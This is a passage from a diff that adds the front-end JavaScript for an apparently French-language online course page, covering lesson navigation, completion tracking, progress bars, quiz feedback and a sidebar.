+  var hasNext = currentLes < mod.lessons.length - 1 || currentMod < MODULES.length - 1;
+
+  document.querySelectorAll('[data-action="prev-lesson"]').forEach(function(b){
+    b.disabled = !hasPrev;
+  });
+  document.querySelectorAll('[data-action="next-lesson"]').forEach(function(b){
+    b.disabled = !hasNext;
+    if (!hasNext) b.textContent = 'Fin du programme';
+  });
+}
+
+/* ══ NAVIGATION ══ */
+function prevLesson() {
+  if (currentMod === null) return;
+  if (currentLes > 0) {
+    openLesson(currentMod, currentLes - 1);
+  } else if (currentMod > 0) {
+    var prevMod = currentMod - 1;
+    openLesson(prevMod, MODULES[prevMod].lessons.length - 1);
+  }
+}
+
+function nextLesson() {
+  if (currentMod === null) return;
+  var mod = MODULES[currentMod];
+  if (currentLes < mod.lessons.length - 1) {
+    openLesson(currentMod, currentLes + 1);
+  } else if (currentMod < MODULES.length - 1) {
+    openLesson(currentMod + 1, 0);
+  }
+}
+
+/* ══ MARK DONE ══ */
+function markDone() {
+  if (currentMod === null) return;
+  var key = currentMod + '-' + currentLes;
+  completed.add(key);
+  var db = document.getElementById('doneBtn');
+  if (db) { db.textContent = '✓ Terminé'; db.classList.add('done'); }
+  var navLes = document.getElementById('navles-' + currentMod + '-' + currentLes);
+  if (navLes) navLes.classList.add('done');
+  updateProgress();
+}
+
+/* ══ PROGRESS ══ */
+function updateProgress() {
+  var total = totalLessons();
+  var done  = completed.size;
+  var pct   = total ? Math.round(done / total * 100) : 0;
+  var bar   = document.getElementById('globalBar');
+  var lbl   = document.getElementById('globalPct');
+  if (bar) bar.style.width = pct + '%';
+  if (lbl) lbl.textContent = pct + '%';
+}
+
+/* ══ SCROLL PROGRESS ══ */
+function updateScrollBar() {
+  var main = document.querySelector('.main');
+  if (!main) return;
+  main.onscroll = function() {
+    var scrolled = main.scrollTop;
+    var total    = main.scrollHeight - main.clientHeight;
+    var pct      = total ? (scrolled / total * 100) : 0;
+    var fill     = document.getElementById('scrollFill');
+    if (fill) fill.style.width = pct + '%';
+  };
+}
+
+/* ══ QUIZ ══ */
+function handleQuiz(btn) {
+  var optBox = btn.closest('.quiz-opts');
+  if (!optBox || optBox.dataset.answered) return;
+  optBox.dataset.answered = '1';
+
+  var isCorrect   = btn.dataset.correct === 'true';
+  var explanation = btn.dataset.msg || '';
+  var decoded     = explanation.replace(/&#39;/g, "'").replace(/&quot;/g, '"').replace(/&amp;/g, '&');
+
+  btn.classList.add(isCorrect ? 'correct' : 'wrong');
+
+  if (!isCorrect) {
+    optBox.querySelectorAll('.quiz-opt').forEach(function(b) {
+      if (b !== btn && b.dataset.correct === 'true') b.classList.add('correct');
+    });
+  }
+
+  var qDiv = btn.closest('.quiz-q');
+  if (qDiv) {
+    var fb = qDiv.querySelector('.quiz-feedback');
+    if (fb) {
+      fb.textContent = (isCorrect ? '✅ ' : '❌ ') + decoded;
+      fb.className   = 'quiz-feedback show ' + (isCorrect ? 'ok' : 'ko');
+    }
+  }
+}
+
+/* ══ SIDEBAR ══ */
+function toggleSidebar() {
+  var sb = document.getElementById('sidebar');
+  if (sb) { sb.classList.contains('open') ? closeSidebar() : openSidebar(); }
+}
+function openSidebar() {
+  var sb = document.getElementById('sidebar');
+  var ov = document.getElementById('sidebarOverlay');
+  if (sb) sb.classList.add('open');
+  if (ov) ov.classList.add('show');
+  if (document.body) document.body.style.overflow = 'hidden';
+}
+function closeSidebar() {
+  var sb = document.getElementById('sidebar');
+  var ov = document.getElementById('sidebarOverlay');
+  if (sb) sb.classList.remove('open');
+  if (ov) ov.classList.remove('show');
+  if (document.body) document.body.style.overflow = '';
+}
+
+/* ══ MASTER EVENT DELEGATION ══ */
+document.addEventListener('click', function(e) {
+  var el = e.target;
+
+  /* Quiz option */
+  var qBtn = el.closest('.quiz-opt[data-correct]');
+  if (qBtn) { handleQuiz(qBtn); return; }
+
+  /* Checklist item */
+  var chkLi = el.closest('[data-action="check"]');
+  if (chkLi) {
+    chkLi.classList.toggle('checked');
+    var box = chkLi.querySelector('.chk-box');
+    if (box) box.textContent = chkLi.classList.contains('checked') ? '✓' : '✓';
+    return;
+  }
+
+  /* Sidebar toggle */
+  if (el.closest('[data-action="toggle-sidebar"]')) { toggleSidebar(); return; }
+
+  /* Close sidebar overlay */
+  if (el.closest('[data-action="close-sidebar"]')) { closeSidebar(); return; }
+
+  /* Mark done */
+  if (el.closest('[data-action="mark-done"]')) { markDone(); return; }
+
+  /* Go home */
+  if (el.closest('[data-action="go-home"]')) { showHome(); return; }
+
+  /* Open lesson (from home cards or nav) */
+  var lesEl = el.closest('[data-action="open-lesson"]');
+  if (lesEl) {
+    openLesson(lesEl.dataset.mi, lesEl.dataset.li);
+    return;
+  }
+
+  /* Open module (toggle nav dropdown) */
+  var modEl = el.closest('[data-action="open-module"]');
+  if (modEl) {
+    var mi = modEl.dataset.mi;
+    var wrap = document.getElementById('navmod-' + mi);
+    if (wrap) wrap.classList.toggle('open');
+    openLesson(mi, 0);
+    return;
+  }
+
+  /* Prev / Next lesson */
+  if (el.closest('[data-action="prev-lesson"]')) { prevLesson(); return; }
+  if (el.closest('[data-action="next-lesson"]')) { nextLesson(); return; }
+});
+
+/* Keyboard shortcuts */
+document.addEventListener('keydown', function(e) {
+  if (e.key === 'Escape') closeSidebar();
+  if (e.key === 'ArrowRight' && currentMod !== null) nextLesson();
+  if (e.key === 'ArrowLeft'  && currentMod !== null) prevLesson();
+});
+
+/* ══ BOOT ══ */
+document.addEventListener('DOMContentLoaded', function() {
+  MODULES = buildModules();
+  buildNav();
+  showHome();
+  updateProgress();
+  updateScrollBar();
+});
+</script>
+</body>
+</html>
